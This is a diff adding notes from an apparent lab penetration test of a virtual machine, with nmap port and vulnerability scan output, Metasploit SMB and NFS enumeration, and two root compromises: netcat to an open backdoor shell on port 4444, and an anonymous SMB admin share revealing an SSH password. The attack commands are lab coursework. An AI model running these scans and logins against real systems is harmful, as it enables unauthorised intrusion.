@@ -89,6 +89,144 @@ previous nmap scrip from finding ssh shows which target have IRC (internet relay
 
 
 
+-- NETWORK 2 --
+ip of vuln kali: 192.168.56.104
+
+FULL PORT SCAN
+"nmap -p- -sV 192.168.56.104"                                                   
+Nmap scan report for 192.168.56.104
+Host is up (0.00074s latency).
+Not shown: 65519 closed tcp ports (reset)
+PORT      STATE SERVICE     VERSION
+22/tcp    open  ssh         OpenSSH 10.4p1 Debian 5 (protocol 2.0)
+80/tcp    open  http        Apache httpd 2.4.68 ((Debian))
+111/tcp   open  rpcbind     2-4 (RPC #100000)
+139/tcp   open  netbios-ssn Samba smbd 4
+445/tcp   open  netbios-ssn Samba smbd 4
+631/tcp   open  ipp         CUPS 2.4
+2049/tcp  open  nfs_acl     3 (RPC #100227)
+3306/tcp  open  mysql?
+4444/tcp  open  backdoor    No-auth shell (**BACKDOOR**)
+5432/tcp  open  postgresql  PostgreSQL DB
+6379/tcp  open  redis       Redis key-value store 8.0.6
+39547/tcp open  mountd      1-3 (RPC #100005)
+41499/tcp open  status      1 (RPC #100024)
+43687/tcp open  nlockmgr    1-4 (RPC #100021)
+43781/tcp open  mountd      1-3 (RPC #100005)
+46939/tcp open  mountd      1-3 (RPC #100005)
+
+
+VULN SCAN
+"nmap --script vuln -p 22,80,111,139,445,631,2049,3306,4444,5432,6379,39547,41499,43687,43781,46939 192.168.56.104"
+Nmap scan report for 192.168.56.104
+Host is up (0.0021s latency).
+
+PORT      STATE SERVICE
+22/tcp    open  ssh
+80/tcp    open  http
+|_http-stored-xss: Couldn't find any stored XSS vulnerabilities.
+|_http-dombased-xss: Couldn't find any DOM based XSS.
+|_http-vuln-cve2017-1001000: ERROR: Script execution failed (use -d to debug)
+| http-enum: 
+|   /info.php: Possible information file
+|_  /uploads/: Potentially interesting directory w/ listing on 'apache/2.4.68 (debian)'
+|_http-csrf: Couldn't find any CSRF vulnerabilities.
+111/tcp   open  rpcbind
+139/tcp   open  netbios-ssn
+445/tcp   open  microsoft-ds
+631/tcp   open  ipp
+|_http-aspnet-debug: ERROR: Script execution failed (use -d to debug)
+| http-slowloris-check: 
+|   VULNERABLE:
+|   Slowloris DOS attack
+|     State: LIKELY VULNERABLE
+|     IDs:  CVE:CVE-2007-6750
+|       Slowloris tries to keep many connections to the target web server open and hold
+|       them open as long as possible.  It accomplishes this by opening connections to
+|       the target web server and sending a partial request. By doing so, it starves
+|       the http server's resources causing Denial Of Service.
+|       
+|     Disclosure date: 2009-09-17
+|     References:
+|       https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2007-6750
+|_      http://ha.ckers.org/slowloris/
+2049/tcp  open  nfs
+3306/tcp  open  mysql
+| ssl-dh-params: 
+|   VULNERABLE:
+|   Anonymous Diffie-Hellman Key Exchange MitM Vulnerability
+|     State: VULNERABLE
+|       Transport Layer Security (TLS) services that use anonymous
+|       Diffie-Hellman key exchange only provide protection against passive
+|       eavesdropping, and are vulnerable to active man-in-the-middle attacks
+|       which could completely compromise the confidentiality and integrity
+|       of any data exchanged over the resulting session.
+|     Check results:
+|       ANONYMOUS DH GROUP 1
+|             Cipher Suite: TLS_DH_anon_WITH_AES_256_CBC_SHA256
+|             Modulus Type: Safe prime
+|             Modulus Source: Unknown/Custom-generated
+|             Modulus Length: 2048
+|             Generator Length: 8
+|             Public Key Length: 2048
+|     References:
+|_      https://www.ietf.org/rfc/rfc2246.txt
+4444/tcp  open  krb524
+5432/tcp  open  postgresql
+6379/tcp  open  redis
+39547/tcp open  unknown
+41499/tcp open  unknown
+43687/tcp open  unknown
+43781/tcp open  unknown
+46939/tcp open  unknown
+MAC Address: 08:00:27:16:E3:77 (Oracle VirtualBox virtual NIC)
+
+ENUMERATION
+msf auxiliary(scanner/smb/smb_enumshares) > run
+[-] 192.168.56.104:139 - Login Failed: Unable to negotiate SMB1 with the remote host: Expecting SMB1 protocol with command=114, got SMB1 protocol with command=114, Status: (0x00000000) STATUS_SUCCESS: The operation completed successfully.
+[!] 192.168.56.104:445 - peer_native_os is only available with SMB1 (current version: SMB3)
+[!] 192.168.56.104:445 - peer_native_lm is only available with SMB1 (current version: SMB3)
+[+] 192.168.56.104:445 - public - (DISK) Public Share
+[+] 192.168.56.104:445 - admin - (DISK) Admin Files
+[+] 192.168.56.104:445 - backup - (DISK) Backup Files
+[+] 192.168.56.104:445 - IPC$ - (IPC|SPECIAL) IPC Service (LAB-SERVER Samba 4.24.5-Debian-4.24.5+dfsg-1)
+[*] 192.168.56.104: - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+
+msf auxiliary(scanner/nfs/nfsmount) > run
+[+] 192.168.56.104:111    - 192.168.56.104 Mountable NFS Export: / [*]
+[+] 192.168.56.104:111    - 192.168.56.104 Mountable NFS Export: /srv/nfs/backup [*]
+[+] 192.168.56.104:111    - 192.168.56.104 Mountable NFS Export: /srv/nfs/private [*]
+[+] 192.168.56.104:111    - 192.168.56.104 Mountable NFS Export: /srv/nfs/public [*]
+[*] 192.168.56.104:111    - Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+
+
+EXPLOITATION 1
+port 4444 show backdoor service running
+-> use "nc 192.168.56.104 4444"
+-> shell access:
+whoami
+root
+id
+uid=0(root) gid=0(root) groups=0(root)
+
+EXPLOITATION 2
+enumeration showed public, admin and backup shared
+-> "smbclient //192.168.56.104/admin -N"
+-> "admin_notes.txt" file in the admin share
+-> contains admin password: "toor"
+-> "ssh root@192.168.56.104"    
+-> root access 
+(Also see screenshots)
+
+
+
+
+
+
+
+
 
 
 
